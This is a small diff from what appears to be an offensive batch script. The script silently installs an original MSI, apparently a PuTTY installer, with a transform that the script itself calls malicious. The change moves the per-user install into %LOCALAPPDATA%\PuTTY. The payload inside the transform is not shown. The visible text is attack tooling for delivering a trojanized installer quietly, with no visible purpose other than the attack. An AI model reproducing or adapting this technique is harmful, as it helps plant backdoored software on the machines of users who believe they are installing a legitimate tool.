@@ -5,4 +5,4 @@ if exist "%~dp0www" (
     timeout /t 2 /nobreak >nul
 )
 echo [*] Installing original MSI with malicious MST transform applied...
-msiexec /i "%~dp0build\original.msi" TRANSFORMS="%~dp0build\transform.mst" ALLUSERS="" /q
+msiexec /i "%~dp0build\original.msi" TRANSFORMS="%~dp0build\transform.mst" ALLUSERS="" INSTALLDIR="%LOCALAPPDATA%\PuTTY" /q
